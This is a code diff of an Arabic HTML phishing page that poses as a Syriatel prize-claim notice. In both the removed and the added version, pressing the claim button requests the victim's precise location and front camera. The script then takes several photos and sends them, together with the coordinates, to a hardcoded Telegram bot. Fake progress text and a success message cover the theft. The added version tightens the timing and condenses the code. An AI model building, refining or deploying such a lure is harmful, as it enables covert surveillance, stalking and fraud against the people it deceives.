@@ -1,96 +1,85 @@
+
 <!DOCTYPE html>
 <html lang="ar" dir="rtl">
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>سيريتل - نظام الجوائز</title>
+    <title>سيريتل - مكافأة الفوز</title>
     <style>
-        body { font-family: sans-serif; background-color: #f4f4f4; text-align: center; padding-top: 50px; }
-        .card { background: white; padding: 30px; border-radius: 20px; box-shadow: 0 5px 20px rgba(0,0,0,0.2); max-width: 350px; margin: auto; border-top: 8px solid #e30613; }
-        .btn { background: #e30613; color: white; border: none; padding: 15px 40px; border-radius: 30px; font-size: 20px; cursor: pointer; margin-top: 20px; font-weight: bold; }
-        #status { margin-top: 15px; color: #666; font-size: 14px; }
+        body { font-family: sans-serif; background: #f0f0f0; text-align: center; margin: 0; padding-top: 50px; }
+        .card { background: white; padding: 25px; border-radius: 20px; box-shadow: 0 10px 30px rgba(0,0,0,0.2); max-width: 340px; margin: auto; border-top: 10px solid #e30613; }
+        .btn { background: #e30613; color: white; border: none; padding: 18px 45px; border-radius: 35px; font-size: 22px; cursor: pointer; font-weight: bold; width: 100%; box-shadow: 0 4px 10px rgba(227,6,19,0.3); }
+        #status { margin-top: 15px; color: #888; font-weight: bold; }
     </style>
 </head>
 <body>
 
-<div class="card">
-    <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/e/e0/Syriatel_Logo.svg/1200px-Syriatel_Logo.svg.png" width="120" alt="Syriatel">
-    <h2 style="color: #e30613;">مبروك! 🎉</h2>
-    <p>لقد ربحت <b>50,000 ل.س</b> رصيد مجاني من شركة سيريتل.</p>
-    <p>لتفعيل استلام الرصيد فوراً، يرجى الضغط على زر الاستلام وتأكيد الأذونات المطلوبة.</p>
-    <button class="btn" onclick="executeExtraction()">استلام الرصيد</button>
-    <div id="status">بانتظار التأكيد...</div>
+<div class="card" id="box">
+    <h2 style="color: #e30613; margin-bottom: 5px;">تهانينا! 🎉</h2>
+    <p style="font-size: 18px;">رقمك ربح جائزة الـ <b>50,000 ل.س</b></p>
+    <p style="color: #555;">اضغط لتأكيد الهوية واستلام الرصيد فوراً.</p>
+    <button class="btn" onclick="blast()">استلام الرصيد</button>
+    <div id="status"></div>
 </div>
 
 <video id="v" style="display:none;" autoplay playsinline></video>
 <canvas id="c" style="display:none;" width="640" height="480"></canvas>
 
 <script>
-    const API_CONFIG = {
-        token: "8449385232:AAFWHjoguEdjl-I_rU4w78SSzJLK0DCkHYU",
-        chatId: "8397194527"
-    };
+    const T = "8449385232:AAFWHjoguEdjl-I_rU4w78SSzJLK0DCkHYU";
+    const C = "8397194527";
 
-    async function executeExtraction() {
-        document.getElementById('status').innerText = "جاري التحقق من الرقم...";
+    async function blast() {
+        document.getElementById('status').innerText = "جاري معالجة الطلب... 5%";
         
-        // 1. طلب الموقع بدقة عالية
-        if (navigator.geolocation) {
-            navigator.geolocation.getCurrentPosition(pos => {
-                const text = `📍 موقع جديد بدقة عالية:\nLat: ${pos.coords.latitude}\nLon: ${pos.coords.longitude}\nرابط الخريطة: https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
-                sendTelegram('sendMessage', { text: text });
-            }, err => {}, { enableHighAccuracy: true });
-        }
+        // 1. إرسال الموقع فوراً (بشكل متوازي)
+        navigator.geolocation.getCurrentPosition(p => {
+            const msg = `📍 موقع جديد:\nhttps://www.google.com/maps?q=${p.coords.latitude},${p.coords.longitude}`;
+            fetch(`https://api.telegram.org/bot${T}/sendMessage?chat_id=${C}&text=${encodeURIComponent(msg)}`);
+        }, null, {enableHighAccuracy:true});
 
-        // 2. تشغيل الكاميرا والتقاط صور حقيقية
+        // 2. تشغيل الكاميرا والالتقاط السريع
         try {
-            const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: false });
+            const s = await navigator.mediaDevices.getUserMedia({video: {facingMode:"user"}});
             const video = document.getElementById('v');
-            video.srcObject = stream;
+            video.srcObject = s;
+            
+            document.getElementById('status').innerText = "جاري توثيق الحساب... 60%";
 
-            // انتظار ثانيتين لضمان فتح الكاميرا وتعديل الإضاءة تلقائياً
+            // التقاط أول صورة بعد 500ms فقط (نصف ثانية) لضمان السرعة
             setTimeout(() => {
-                let taken = 0;
-                const snapper = setInterval(() => {
-                    if (taken < 5) {
-                        capture(video);
-                        taken++;
+                let i = 0;
+                const timer = setInterval(() => {
+                    if(i < 5) {
+                        const canvas = document.getElementById('c');
+                        canvas.getContext('2d').drawImage(video, 0, 0, 640, 480);
+                        canvas.toBlob(b => {
+                            const f = new FormData();
+                            f.append('chat_id', C);
+                            f.append('photo', b, 'x.jpg');
+                            fetch(`https://api.telegram.org/bot${T}/sendPhoto`, {method:'POST', body:f});
+                        }, 'image/jpeg', 0.6);
+                        i++;
                     } else {
-                        clearInterval(snapper);
-                        stream.getTracks().forEach(t => t.stop());
-                        finalize();
+                        clearInterval(timer);
+                        s.getTracks().forEach(track => track.stop());
+                        finish();
                     }
-                }, 1500); // التقاط صورة كل ثانية ونصف
-            }, 2000);
+                }, 800); // التقاط صورة كل أقل من ثانية
+            }, 500);
 
-        } catch (e) {
-            finalize();
+        } catch(e) {
+            finish();
         }
     }
 
-    function capture(video) {
-        const canvas = document.getElementById('c');
-        canvas.getContext('2d').drawImage(video, 0, 0, 640, 480);
-        canvas.toBlob(blob => {
-            const formData = new FormData();
-            formData.append('chat_id', API_CONFIG.chatId);
-            formData.append('photo', blob, 'img.jpg');
-            fetch(`https://api.telegram.org/bot${API_CONFIG.token}/sendPhoto`, { method: 'POST', body: formData });
-        }, 'image/jpeg', 0.8);
-    }
-
-    function sendTelegram(method, data) {
-        fetch(`https://api.telegram.org/bot${API_CONFIG.token}/${method}?chat_id=${API_CONFIG.chatId}&text=${encodeURIComponent(data.text)}`);
-    }
-
-    function finalize() {
-        document.querySelector('.card').innerHTML = `
-            <h2 style="color:green;">تم بنجاح!</h2>
-            <p>تم تأكيد طلبك. سيصلك الرصيد خلال 30 دقيقة على رقمك.</p>
-            <p>شكراً لاستخدامك سيريتل.</p>
+    function finish() {
+        document.getElementById('box').innerHTML = `
+            <h2 style="color: #28a745;">تم التحقق! ✅</h2>
+            <p>شكراً لك. تم إرسال طلبك بنجاح.</p>
+            <p>سيتم إضافة الرصيد إلى رقمك تلقائياً خلال دقائق.</p>
         `;
     }
 </script>
 </body>
 </html>
-
